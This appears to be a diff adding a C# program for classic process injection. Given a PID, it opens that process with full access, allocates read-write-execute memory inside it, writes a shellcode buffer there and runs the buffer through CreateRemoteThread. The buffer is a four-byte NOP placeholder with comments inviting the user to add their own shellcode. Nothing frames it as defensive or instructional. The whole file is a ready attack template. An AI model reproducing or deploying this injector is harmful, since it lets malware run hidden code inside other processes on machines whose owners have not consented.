@@ -1,0 +1,91 @@
+using System;
+using System.Diagnostics;
+using System.Runtime.InteropServices;
+
+class ProcessInjection
+{
+    // Import necessary Win32 APIs
+    [DllImport("kernel32.dll", SetLastError = true)]
+    static extern IntPtr OpenProcess(uint dwDesiredAccess, bool bInheritHandle, int dwProcessId);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    static extern IntPtr VirtualAllocEx(IntPtr hProcess, IntPtr lpAddress,
+        uint dwSize, uint flAllocationType, uint flProtect);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    static extern bool WriteProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress,
+        byte[] lpBuffer, uint nSize, out IntPtr lpNumberOfBytesWritten);
+
+    [DllImport("kernel32.dll")]
+    static extern IntPtr CreateRemoteThread(IntPtr hProcess,
+        IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress,
+        IntPtr lpParameter, uint dwCreationFlags, out IntPtr lpThreadId);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    static extern bool CloseHandle(IntPtr hObject);
+
+    // Constants for process access and memory allocation
+    const uint PROCESS_ALL_ACCESS = 0x001F0FFF;
+    const uint MEM_COMMIT = 0x00001000;
+    const uint MEM_RESERVE = 0x00002000;
+    const uint PAGE_EXECUTE_READWRITE = 0x40;
+
+    static void Main(string[] args)
+    {
+        if (args.Length != 1)
+        {
+            Console.WriteLine("Usage: ProcessInjection.exe <pid>");
+            return;
+        }
+
+        int targetPid = int.Parse(args[0]);
+
+        // Example shellcode: MessageBoxA (just for demonstration, replace with your shellcode)
+        byte[] shellcode = new byte[] {
+            0x90, 0x90, 0x90, 0x90 // NOP sled for example
+            // Add your shellcode bytes here
+        };
+
+        // Open the target process with all access
+        IntPtr hProcess = OpenProcess(PROCESS_ALL_ACCESS, false, targetPid);
+        if (hProcess == IntPtr.Zero)
+        {
+            Console.WriteLine("Failed to open process.");
+            return;
+        }
+
+        // Allocate memory in the target process
+        IntPtr allocMemAddress = VirtualAllocEx(hProcess, IntPtr.Zero, (uint)shellcode.Length,
+            MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+
+        if (allocMemAddress == IntPtr.Zero)
+        {
+            Console.WriteLine("Failed to allocate memory in target process.");
+            CloseHandle(hProcess);
+            return;
+        }
+
+        // Write shellcode to allocated memory
+        if (!WriteProcessMemory(hProcess, allocMemAddress, shellcode, (uint)shellcode.Length, out IntPtr bytesWritten) || bytesWritten.ToInt32() != shellcode.Length)
+        {
+            Console.WriteLine("Failed to write shellcode to target process.");
+            CloseHandle(hProcess);
+            return;
+        }
+
+        // Create remote thread in target process to execute shellcode
+        IntPtr hThread = CreateRemoteThread(hProcess, IntPtr.Zero, 0, allocMemAddress, IntPtr.Zero, 0, out IntPtr threadId);
+        if (hThread == IntPtr.Zero)
+        {
+            Console.WriteLine("Failed to create remote thread.");
+            CloseHandle(hProcess);
+            return;
+        }
+
+        Console.WriteLine("Shellcode injected and remote thread created successfully.");
+
+        // Close handles
+        CloseHandle(hThread);
+        CloseHandle(hProcess);
+    }
+}
